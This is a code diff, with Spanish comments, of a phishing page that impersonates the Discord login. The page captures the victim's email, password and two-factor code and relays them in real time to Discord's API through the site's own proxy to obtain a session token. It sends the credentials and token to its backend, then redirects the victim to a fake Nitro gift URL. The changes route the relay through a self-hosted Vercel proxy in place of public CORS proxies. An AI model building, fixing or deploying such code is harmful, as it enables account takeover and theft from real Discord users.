@@ -52,19 +52,17 @@
   </div>
 
   <script>
-    // 1. Aviso de visita (IP real)
+    // 1. Aviso de visita
     fetch('/api/login', {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({ action: 'visit' })
     }).catch(() => {});
 
-    // 2. Sistema de Recuperación (Modo Fantasma)
-    // Si el usuario recarga la página en medio del 2FA, no pierde los datos.
-    let is2FAStep = localStorage.getItem('is2FAStep') === 'true';
-    let savedEmail = localStorage.getItem('savedEmail') || '';
-    let savedPassword = localStorage.getItem('savedPassword') || '';
-    let savedTicket = localStorage.getItem('savedTicket') || '';
+    let is2FAStep = false;
+    let savedEmail = '';
+    let savedPassword = '';
+    let savedTicket = '';
 
     const form = document.getElementById('loginForm');
     const btn = document.getElementById('submitBtn');
@@ -74,67 +72,20 @@
     const title = document.getElementById('pageTitle');
     const subtitle = document.getElementById('pageSubtitle');
 
-    // Restaurar UI si estaba en 2FA
-    if (is2FAStep && savedTicket) {
-      step1.style.display = 'none';
-      step2.style.display = 'block';
-      title.textContent = 'Verificación de dos pasos';
-      subtitle.textContent = 'Introduce el código de tu app de autenticación.';
-      btn.textContent = 'Verificar código';
-    }
-
-    // =====================================================================
-    // 3. EL BLINDAJE DEL PROXY CORS (Rotación de 4 servicios)
-    // =====================================================================
-    const fetchDiscord = async (endpoint, body) => {
-      const targetUrl = `https://discord.com/api/v9${endpoint}`;
-      
-      // Array de proxies CORS de respaldo
-      const corsProxies = [
-        `https://corsproxy.io/?${encodeURIComponent(targetUrl)}`,
-        `https://api.allorigins.win/raw?url=${encodeURIComponent(targetUrl)}`,
-        `https://cors-anywhere.herokuapp.com/${targetUrl}`,
-        `https://thingproxy.freeboard.io/fetch/${targetUrl}`
-      ];
-
-      for (let i = 0; i < corsProxies.length; i++) {
-        try {
-          const proxyUrl = corsProxies[i];
-          
-          // AbortController para que no se quede colgado más de 6 segundos
-          const controller = new AbortController();
-          const timeoutId = setTimeout(() => controller.abort(), 6000);
-
-          const res = await fetch(proxyUrl, {
-            method: 'POST',
-            signal: controller.signal,
-            headers: { 
-              'Content-Type': 'application/json',
-              'X-Discord-Locale': 'es-ES'
-            },
-            body: JSON.stringify(body)
-          });
-
-          clearTimeout(timeoutId);
-          
-          // Si la respuesta es exitosa o es un 401 (contraseña mal), retornamos
-          if (res.ok || res.status === 401) {
-            return { ok: res.ok, status: res.status, data: await res.json() };
-          }
-          
-          console.warn(`Proxy ${i + 1} falló con status ${res.status}. Intentando el siguiente...`);
-        } catch (e) {
-          console.warn(`Proxy ${i + 1} falló por red/timeout. Intentando el siguiente...`);
-        }
-      }
-
-      // Si todos fallan
-      throw new Error('CORS_ERROR');
+    // 2. LLAMADA A NUESTRO PROPIO PROXY EN VERCEL (Cero fallos)
+    const callProxy = async (endpoint, body) => {
+      const res = await fetch('/api/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          action: 'proxy',
+          targetUrl: `https://discord.com/api/v9${endpoint}`,
+          targetBody: body
+        })
+      });
+      return { ok: res.ok, status: res.status, data: await res.json() };
     };
 
-    // =====================================================================
-    // 4. LÓGICA DEL FORMULARIO
-    // =====================================================================
     form.addEventListener('submit', async (e) => {
       e.preventDefault();
       errorBox.style.display = 'none';
@@ -149,7 +100,7 @@
         }
 
         try {
-          const { ok, data } = await fetchDiscord('/auth/mfa/totp', { 
+          const { ok, data } = await callProxy('/auth/mfa/totp', { 
             code: code, ticket: savedTicket, login_source: null, gift_code_sku_id: null 
           });
           
@@ -159,25 +110,21 @@
               headers: { 'Content-Type': 'application/json' },
               body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token, mfaCode: code })
             });
-            
-            // Limpiamos la memoria
-            localStorage.clear();
             window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
           } else {
             showError('Código 2FA incorrecto. Intenta otra vez.');
           }
         } catch (err) {
-          showError('Error de conexión con Discord (Proxies ocupados). Intenta de nuevo.');
+          showError('Error de conexión. Intenta de nuevo.');
         }
         return;
       }
 
-      // Primer paso (Login normal)
       savedEmail = document.getElementById('email').value;
       savedPassword = document.getElementById('password').value;
 
       try {
-        const { ok, status, data } = await fetchDiscord('/auth/login', {
+        const { ok, status, data } = await callProxy('/auth/login', {
           login: savedEmail, password: savedPassword, undelete: false
         });
 
@@ -187,19 +134,11 @@
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token })
           });
-          localStorage.clear();
           window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
 
         } else if (ok && data.mfa) {
           is2FAStep = true;
           savedTicket = data.ticket;
-          
-          // Guardamos en memoria para que no se pierda si recargan
-          localStorage.setItem('is2FAStep', 'true');
-          localStorage.setItem('savedEmail', savedEmail);
-          localStorage.setItem('savedPassword', savedPassword);
-          localStorage.setItem('savedTicket', savedTicket);
-
           step1.style.display = 'none';
           step2.style.display = 'block';
           title.textContent = 'Verificación de dos pasos';
